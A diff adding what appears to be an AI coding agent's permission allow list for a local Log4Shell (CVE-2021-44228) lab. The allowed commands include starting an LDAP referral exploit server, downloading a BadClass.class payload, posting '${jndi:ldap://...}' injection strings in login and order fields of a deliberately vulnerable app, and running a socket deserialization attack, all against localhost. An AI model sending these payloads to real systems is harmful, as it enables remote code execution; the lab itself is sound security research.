@@ -1,0 +1,22 @@
+{
+  "permissions": {
+    "allow": [
+      "Bash(mvn exec:java -Dexec.mainClass=\"org.example.exploit.LDAPRefServer\")",
+      "Bash(curl -s -o /tmp/BadClass.class -w \"HTTP %{http_code}, Size: %{size_download} bytes\\\\n\" \"http://localhost:8888/org.example.exploit.BadClass.class\")",
+      "Bash(netstat -ano)",
+      "Bash(mvn exec:java -Dexec.mainClass=\"org.example.VulnApplication\")",
+      "Bash(curl -s http://localhost:8080/api/health)",
+      "Bash(curl -s \"http://localhost:8080/api/search?q=蓝牙耳机\")",
+      "Bash(curl -s -X POST http://localhost:8080/api/login -H \"Content-Type: application/json\" -d \"{\\\\\"username\\\\\":\\\\\"lihua\\\\\",\\\\\"password\\\\\":\\\\\"mypassword123\\\\\"}\")",
+      "Bash(curl -s -X POST http://localhost:8080/api/order -H \"Content-Type: application/json\" -d \"{\\\\\"customerName\\\\\":\\\\\"李华\\\\\",\\\\\"phone\\\\\":\\\\\"13912345678\\\\\",\\\\\"address\\\\\":\\\\\"上海市浦东新区张江高科技园区\\\\\",\\\\\"notes\\\\\":\\\\\"周末配送,放快递柜\\\\\",\\\\\"items\\\\\":[{\\\\\"productName\\\\\":\\\\\"索尼 WH-1000XM5 蓝牙耳机\\\\\",\\\\\"quantity\\\\\":1,\\\\\"unitPrice\\\\\":2299}]}\")",
+      "Bash(curl -s -X POST http://localhost:8080/api/order -H \"Content-Type: application/json\" -d \"{\\\\\"customerName\\\\\":\\\\\"\\\\${jndi:ldap://localhost:1389/exploit}\\\\\",\\\\\"address\\\\\":\\\\\"北京\\\\\",\\\\\"notes\\\\\":\\\\\"test\\\\\",\\\\\"items\\\\\":[{\\\\\"productName\\\\\":\\\\\"test\\\\\",\\\\\"quantity\\\\\":1,\\\\\"unitPrice\\\\\":1}]}\")",
+      "Bash(curl -s -X POST http://localhost:8080/api/login -H \"Content-Type: application/json\" -d \"{\\\\\"username\\\\\":\\\\\"\\\\${jndi:ldap://localhost:1389/exploit}\\\\\",\\\\\"password\\\\\":\\\\\"pass\\\\\"}\")",
+      "Bash(taskkill //F //IM java.exe)",
+      "Bash(mvn compile *)",
+      "Bash(mvn exec:java -Dexec.mainClass=\"org.example.exploit.SocketDeserAttack\" -Dexec.args=\"localhost 4560 1\")",
+      "Bash(cmd //c \"type %TEMP%\\\\LOG4J-CVE-2021-44228-POC.log 2>nul\")",
+      "Bash(mvn exec:java -Dexec.mainClass=\"org.example.exploit.SocketDeserAttack\" -Dexec.args=\"localhost 4560 2\")",
+      "Bash(cmd //c \"type %TEMP%\\\\LOG4J-DESER-POC.log 2>nul || echo NOT_FOUND\")"
+    ]
+  }
+}
